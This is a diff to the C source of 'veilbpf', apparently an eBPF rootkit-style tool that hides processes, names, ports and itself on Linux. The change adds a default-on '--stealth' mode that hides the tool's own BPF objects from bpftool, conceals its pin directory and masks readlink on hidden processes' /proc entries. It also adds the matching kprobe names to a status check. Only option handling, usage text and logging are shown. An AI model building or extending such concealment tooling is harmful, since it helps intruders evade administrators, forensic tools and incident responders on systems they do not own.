@@ -206,11 +206,12 @@ static void log_summary(const struct veilbpf_loader *ld,
 			const struct veilbpf_config *cfg, int npids)
 {
 	fprintf(stderr,
-		"veilbpf: active: pids=%d comms=%d names=%d ports=%d lsm=%s variant=%s pin=%s\n",
+		"veilbpf: active: pids=%d comms=%d names=%d ports=%d lsm=%s variant=%s pin=%s stealth=%s\n",
 		npids, cfg->ncomms, cfg->nnames, cfg->nports,
 		loader_lsm_active(ld) ? "on" : "off",
 		loader_variant(ld),
-		cfg->pin ? "on" : "off");
+		cfg->pin ? "on" : "off",
+		loader_stealth_active(ld) ? "on" : "off");
 }
 
 static int write_pidfile(const char *path)
@@ -490,6 +491,9 @@ static void run_usage(FILE *f)
 "  --children / --no-children      hide descendants (default: on)\n"
 "  --hide-self / --no-hide-self    hide the daemon itself (default: on)\n"
 "  --pin / --no-pin                crash-surviving bpffs pins (default: OFF)\n"
+"  --stealth / --no-stealth        kernel-level self-hiding: hide own BPF\n"
+"                                  objects from bpftool, hide pin dir and mask\n"
+"                                  readlink(/proc/<hidden_pid>/...) (default: ON)\n"
 "  --no-lsm                        do not load BPF LSM companion\n"
 "  --force-legacy                  force the compat (4.17-5.9) BPF variant\n"
 "\n"
@@ -715,6 +719,10 @@ int cmd_run(int argc, char **argv)
 			cfg.pin = 1;
 		} else if (!strcmp(name, "--no-pin")) {
 			cfg.pin = 0;
+		} else if (!strcmp(name, "--stealth")) {
+			cfg.stealth = 1;
+		} else if (!strcmp(name, "--no-stealth")) {
+			cfg.stealth = 0;
 		} else if (!strcmp(name, "--no-lsm")) {
 			no_lsm = true;
 		} else if (!strcmp(name, "--force-legacy")) {
@@ -734,6 +742,7 @@ int cmd_run(int argc, char **argv)
 		     !strcmp(name, "--ephemeral") || !strcmp(name, "--self-delete") ||
 		     !strcmp(name, "--no-lsm") || !strcmp(name, "--force-legacy") ||
 		     !strcmp(name, "--pin") || !strcmp(name, "--no-pin") ||
+		     !strcmp(name, "--stealth") || !strcmp(name, "--no-stealth") ||
 		     !strcmp(name, "--hide-self") || !strcmp(name, "--no-hide-self") ||
 		     !strcmp(name, "--children") || !strcmp(name, "--hide-children") ||
 		     !strcmp(name, "--no-children") || !strcmp(name, "--no-pidfile")) &&
@@ -911,7 +920,10 @@ int cmd_status(const char *conf_path, const char *pidfile)
 		"kretprobe_read_2", "kretprobe_read_3", "kretprobe_read_4",
 		"kprobe_recvfrom", "kretprobe_recvfrom",
 		"kprobe_recvmsg", "kretprobe_recvmsg",
-		"lsm_file_open", "lsm_inode_getattr", NULL
+		"lsm_file_open", "lsm_inode_getattr",
+		"kprobe_bpf", "kretprobe_bpf",
+		"kprobe_readlink", "kretprobe_readlink",
+		"kprobe_readlinkat", "kretprobe_readlinkat", NULL
 	};
 
 	printf("veilbpf %s status\n", VEILBPF_VERSION);
